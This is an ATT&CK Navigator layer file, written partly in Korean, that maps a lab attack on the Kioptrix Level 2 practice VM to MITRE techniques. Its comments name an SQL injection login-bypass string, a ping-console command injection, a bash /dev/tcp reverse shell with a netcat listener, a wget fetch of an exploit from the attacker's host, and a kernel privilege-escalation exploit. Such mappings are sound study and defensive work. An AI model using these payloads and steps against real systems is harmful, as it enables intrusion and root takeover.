@@ -1,0 +1,140 @@
+{
+  "name": "Kioptrix Level 2",
+  "versions": {
+    "attack": "16",
+    "navigator": "5.1.0",
+    "layer": "4.5"
+  },
+  "domain": "enterprise-attack",
+  "description": "Kioptrix Level 1.1 (#2) 공격 체인 ATT&CK 매핑 (생성 2026-12-14). 색 = 택틱별. 매핑 제외: searchsploit/익스선택/msf 콘솔 등 공격자측 행위(타깃 흔적 없음).",
+  "filters": {
+    "platforms": [
+      "PRE",
+      "Windows",
+      "Linux",
+      "macOS",
+      "Network",
+      "Containers"
+    ]
+  },
+  "sorting": 0,
+  "layout": {
+    "layout": "side",
+    "aggregateFunction": "average",
+    "showID": true,
+    "showName": true,
+    "showAggregateScores": false,
+    "countUnscored": false,
+    "expandedSubtechniques": "annotated"
+  },
+  "hideDisabled": false,
+  "techniques": [
+    {
+      "techniqueID": "T1595",
+      "tactic": "reconnaissance",
+      "enabled": true,
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1595.001",
+      "tactic": "reconnaissance",
+      "color": "#5b6fb3",
+      "enabled": true,
+      "comment": "nmap -sn 192.168.x.0/24 (IP 대역 스윕, 호스트 디스커버리)"
+    },
+    {
+      "techniqueID": "T1595.002",
+      "tactic": "reconnaissance",
+      "color": "#5b6fb3",
+      "enabled": true,
+      "comment": "nmap -sV -sC (버전/서비스 식별로 취약 후보 탐색)"
+    },
+    {
+      "techniqueID": "T1190",
+      "tactic": "initial-access",
+      "color": "#2e8b8b",
+      "enabled": true,
+      "comment": "SQLi 인증 우회(admin ' or '1'='1 --) + ping 콘솔 OS 커맨드 인젝션 / CWE-89, CWE-78"
+    },
+    {
+      "techniqueID": "T1059",
+      "tactic": "execution",
+      "enabled": true,
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1059.004",
+      "tactic": "execution",
+      "color": "#c0392b",
+      "enabled": true,
+      "comment": "bash /dev/tcp 리버스 쉘 (apache 쉘), nc -lnvp 4444 수신"
+    },
+    {
+      "techniqueID": "T1105",
+      "tactic": "command-and-control",
+      "color": "#7d3c98",
+      "enabled": true,
+      "comment": "wget http://<kali>/9545.c — 공격자 http.server에서 익스 반입 (보조 매핑)"
+    },
+    {
+      "techniqueID": "T1068",
+      "tactic": "privilege-escalation",
+      "color": "#d68910",
+      "enabled": true,
+      "comment": "sock_sendpage 커널 익스(9545.c, CVE-2009-2692) 실행 → apache→root"
+    },
+    {
+      "techniqueID": "T1027",
+      "tactic": "defense-evasion",
+      "enabled": true,
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1027.004",
+      "tactic": "defense-evasion",
+      "color": "#7f8c8d",
+      "enabled": true,
+      "comment": "(선택) 타깃에서 gcc로 익스 컴파일 — 형식상 해당, 랩에선 회피 의도 아님"
+    }
+  ],
+  "gradient": {
+    "colors": [
+      "#ffffff",
+      "#66b1ff"
+    ],
+    "minValue": 0,
+    "maxValue": 100
+  },
+  "legendItems": [
+    {
+      "label": "Reconnaissance (T1595)",
+      "color": "#5b6fb3"
+    },
+    {
+      "label": "Initial Access (T1190)",
+      "color": "#2e8b8b"
+    },
+    {
+      "label": "Execution (T1059.004)",
+      "color": "#c0392b"
+    },
+    {
+      "label": "Command & Control (T1105)",
+      "color": "#7d3c98"
+    },
+    {
+      "label": "Privilege Escalation (T1068)",
+      "color": "#d68910"
+    },
+    {
+      "label": "Defense Evasion (T1027.004, 선택)",
+      "color": "#7f8c8d"
+    }
+  ],
+  "metadata": [],
+  "links": [],
+  "showTacticRowBackground": true,
+  "tacticRowBackground": "#2c3e50",
+  "selectTechniquesAcrossTactics": true,
+  "selectSubtechniquesWithParent": false
+}
